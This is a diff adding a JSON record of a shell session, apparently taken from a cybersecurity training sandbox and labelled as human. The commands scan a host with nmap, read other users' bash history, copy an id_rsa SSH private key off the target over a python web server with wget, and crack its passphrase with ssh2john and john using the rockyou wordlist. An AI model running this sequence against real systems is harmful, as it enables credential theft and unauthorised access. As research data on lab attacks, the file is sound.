@@ -1,0 +1,353 @@
+{
+ "session_id": "svabensky-Locust_3302_2022-05-04_sandbox-670-0",
+ "user": "",
+ "src_ip": "",
+ "src_port": 0,
+ "started_epoch": 1651659039.74,
+ "mode": "exec",
+ "commands": [
+  {
+   "index": 0,
+   "text": "nmap 172.18.1.5",
+   "t_start": 0.0,
+   "t_enter": 0.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 1,
+   "text": "nmap 172.18.1.5 -p10000",
+   "t_start": 8.631999969482422,
+   "t_enter": 8.631999969482422,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 2,
+   "text": "nmap 172.18.1.5 -p10000 -sC -sV",
+   "t_start": 52.819000005722046,
+   "t_enter": 52.819000005722046,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 3,
+   "text": "ip addr show",
+   "t_start": 402.0309998989105,
+   "t_enter": 402.0309998989105,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 4,
+   "text": "ls",
+   "t_start": 538.2239999771118,
+   "t_enter": 538.2239999771118,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 5,
+   "text": "cd ..",
+   "t_start": 540.1800000667572,
+   "t_enter": 540.1800000667572,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 6,
+   "text": "cd ..",
+   "t_start": 541.260999917984,
+   "t_enter": 541.260999917984,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 7,
+   "text": "cd ..",
+   "t_start": 542.154000043869,
+   "t_enter": 542.154000043869,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 8,
+   "text": "cd ...",
+   "t_start": 544.0079998970032,
+   "t_enter": 544.0079998970032,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 9,
+   "text": "cd /root",
+   "t_start": 546.2969999313354,
+   "t_enter": 546.2969999313354,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 10,
+   "text": "ls",
+   "t_start": 547.0759999752045,
+   "t_enter": 547.0759999752045,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 11,
+   "text": "cat WARNING*",
+   "t_start": 551.8029999732971,
+   "t_enter": 551.8029999732971,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 12,
+   "text": "ls",
+   "t_start": 568.8840000629425,
+   "t_enter": 568.8840000629425,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 13,
+   "text": "ls -la",
+   "t_start": 570.7690000534058,
+   "t_enter": 570.7690000534058,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 14,
+   "text": "cd /home",
+   "t_start": 580.106999874115,
+   "t_enter": 580.106999874115,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 15,
+   "text": "ls",
+   "t_start": 580.4460000991821,
+   "t_enter": 580.4460000991821,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 16,
+   "text": "cd alice",
+   "t_start": 585.3900001049042,
+   "t_enter": 585.3900001049042,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 17,
+   "text": "ls",
+   "t_start": 585.7290000915527,
+   "t_enter": 585.7290000915527,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 18,
+   "text": "ls -la",
+   "t_start": 586.6459999084473,
+   "t_enter": 586.6459999084473,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 19,
+   "text": "cd ../eve",
+   "t_start": 589.2000000476837,
+   "t_enter": 589.2000000476837,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 20,
+   "text": "ls",
+   "t_start": 589.5539999008179,
+   "t_enter": 589.5539999008179,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 21,
+   "text": "ls -la",
+   "t_start": 590.4219999313354,
+   "t_enter": 590.4219999313354,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 22,
+   "text": "cat .bash_history",
+   "t_start": 594.4289999008179,
+   "t_enter": 594.4289999008179,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 23,
+   "text": "ls",
+   "t_start": 627.5199999809265,
+   "t_enter": 627.5199999809265,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 24,
+   "text": "cd .ssh",
+   "t_start": 630.0789999961853,
+   "t_enter": 630.0789999961853,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 25,
+   "text": "ls",
+   "t_start": 630.4679999351501,
+   "t_enter": 630.4679999351501,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 26,
+   "text": "python -m http.server",
+   "t_start": 643.9739999771118,
+   "t_enter": 643.9739999771118,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 27,
+   "text": "python3 -m http.server",
+   "t_start": 672.6529998779297,
+   "t_enter": 672.6529998779297,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 28,
+   "text": "scp -r 172.18.1.5:8080/* .",
+   "t_start": 713.441999912262,
+   "t_enter": 713.441999912262,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 29,
+   "text": "wget 172.18.1.5:8000/id_rsa",
+   "t_start": 882.2309999465942,
+   "t_enter": 882.2309999465942,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 30,
+   "text": "ls",
+   "t_start": 883.5720000267029,
+   "t_enter": 883.5720000267029,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 31,
+   "text": "./ssh2john.py --help",
+   "t_start": 891.6819999217987,
+   "t_enter": 891.6819999217987,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 32,
+   "text": "./ssh2john.py id_rsa",
+   "t_start": 895.085000038147,
+   "t_enter": 895.085000038147,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 33,
+   "text": "./ssh2john.py id_rsa > john.thing",
+   "t_start": 901.8359999656677,
+   "t_enter": 901.8359999656677,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 34,
+   "text": "ls",
+   "t_start": 902.5590000152588,
+   "t_enter": 902.5590000152588,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 35,
+   "text": "cat john.thing",
+   "t_start": 906.8810000419617,
+   "t_enter": 906.8810000419617,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 36,
+   "text": "cat john.thing",
+   "t_start": 963.4839999675751,
+   "t_enter": 963.4839999675751,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 37,
+   "text": "john --wordlist=/usr/share/wordlists/rockyou.txt john.thing",
+   "t_start": 986.1600000858307,
+   "t_enter": 986.1600000858307,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  }
+ ],
+ "label": "human"
+}
